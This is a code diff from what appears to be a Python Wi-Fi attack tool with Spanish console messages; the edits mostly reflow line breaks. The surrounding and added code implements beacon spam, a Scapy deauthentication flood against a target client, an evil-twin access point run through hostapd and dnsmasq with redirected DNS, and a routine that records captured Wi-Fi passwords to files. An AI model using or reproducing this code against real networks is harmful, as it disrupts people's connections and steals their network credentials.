@@ -63,12 +63,8 @@ class WifiAttack:
 
     def beacon_spam(self, ssid_base="ANUBIS_"):
         self.ataca_activo = True
-        self.sentinel.console.print(
-            f"[cyan][*] Lanzando Beacon Spam en {self.iface_mon}...[/cyan]"
-        )
-        self.sentinel.reportes.registrar_evento(
-            "WIFI", f"Iniciando Beacon Spam: {ssid_base}"
-        )
+        self.sentinel.console.print(f"[cyan][*] Lanzando Beacon Spam en {self.iface_mon}...[/cyan]")
+        self.sentinel.reportes.registrar_evento("WIFI", f"Iniciando Beacon Spam: {ssid_base}")
 
         def spam():
             while self.ataca_activo:
@@ -100,35 +96,23 @@ class WifiAttack:
             )
             return
 
-        self.sentinel.console.print(
-            f"[cyan][*] Desautenticando {target_mac} de {ap_mac}...[/cyan]"
-        )
+        self.sentinel.console.print(f"[cyan][*] Desautenticando {target_mac} de {ap_mac}...[/cyan]")
         pkt = (
-            RadioTap()
-            / Dot11(addr1=target_mac, addr2=ap_mac, addr3=ap_mac)
-            / Dot11Deauth(reason=7)
+            RadioTap() / Dot11(addr1=target_mac, addr2=ap_mac, addr3=ap_mac) / Dot11Deauth(reason=7)
         )
         sendp(pkt, iface=self.iface_mon, count=200, inter=0.05, verbose=0)
-        self.sentinel.reportes.registrar_evento(
-            "WIFI", f"Deauth real enviado a {target_mac}"
-        )
+        self.sentinel.reportes.registrar_evento("WIFI", f"Deauth real enviado a {target_mac}")
 
     def _run(self, cmd: list[str]) -> None:
         try:
-            subprocess.run(
-                cmd, check=False, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL
-            )
+            subprocess.run(cmd, check=False, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
         except Exception as e:
-            self.sentinel.console.print(
-                f"[red][!] Error ejecutando {cmd[0]}: {e}[/red]"
-            )
+            self.sentinel.console.print(f"[red][!] Error ejecutando {cmd[0]}: {e}[/red]")
 
     def _on_credential_captured(self, ssid: str, password: str, ip: str) -> None:
         try:
             ts = time.strftime("%Y%m%d_%H%M%S")
-            temp_file = (
-                Path(tempfile.gettempdir()) / f"captura_evil_twin_{ssid}_{ts}.txt"
-            )
+            temp_file = Path(tempfile.gettempdir()) / f"captura_evil_twin_{ssid}_{ts}.txt"
 
             contenido = (
                 "=== REGISTRO DE CAPTURA EVIL TWIN ===\n"
@@ -154,9 +138,7 @@ class WifiAttack:
             self.sentinel.console.print(
                 f"\n[bold green][+] CREDENCIAL CAPTURADA Y FIRMADA:[/bold green] {password}"
             )
-            self.sentinel.console.print(
-                f"[dim]    Evidencia asegurada en: {final_dir.name}[/dim]"
-            )
+            self.sentinel.console.print(f"[dim]    Evidencia asegurada en: {final_dir.name}[/dim]")
             self.sentinel.reportes.registrar_evento(
                 "WIFI", f"Credencial capturada para SSID: {ssid}"
             )
@@ -193,9 +175,7 @@ class WifiAttack:
             )
 
         if sys.platform != "linux":
-            self.sentinel.console.print(
-                f"[dim][SIM] AP Virtual '{ssid}' en canal {canal}...[/dim]"
-            )
+            self.sentinel.console.print(f"[dim][SIM] AP Virtual '{ssid}' en canal {canal}...[/dim]")
             return
 
         self._run(["sudo", "systemctl", "stop", "NetworkManager"])
@@ -253,33 +233,25 @@ class WifiAttack:
         )
         self._temp_files.append(dnsmasq_conf)
 
-        subprocess.Popen(
-            ["sudo", "hostapd", str(hostapd_conf)], stdout=subprocess.DEVNULL
-        )
+        subprocess.Popen(["sudo", "hostapd", str(hostapd_conf)], stdout=subprocess.DEVNULL)
         subprocess.Popen(
             ["sudo", "dnsmasq", "-C", str(dnsmasq_conf), "-d"],
             stdout=subprocess.DEVNULL,
         )
 
         self.sentinel.reportes.registrar_evento("WIFI", f"Evil Twin activo: {ssid}")
-        self.sentinel.console.print(
-            "[green][+] Red AP y DNS redirigidos activos.[/green]"
-        )
+        self.sentinel.console.print("[green][+] Red AP y DNS redirigidos activos.[/green]")
 
     def detener_ataques(self):
         self.ataca_activo = False
-        self.sentinel.console.print(
-            "[cyan][*] Abortando ataques y limpiando sistema...[/cyan]"
-        )
+        self.sentinel.console.print("[cyan][*] Abortando ataques y limpiando sistema...[/cyan]")
 
         if self._portal_server is not None:
             try:
                 self._portal_server.detener()
                 self.sentinel.console.print("[green][+] Portal web detenido.[/green]")
             except Exception as e:
-                self.sentinel.console.print(
-                    f"[red][!] Error deteniendo portal web: {e}[/red]"
-                )
+                self.sentinel.console.print(f"[red][!] Error deteniendo portal web: {e}[/red]")
             finally:
                 self._portal_server = None
 
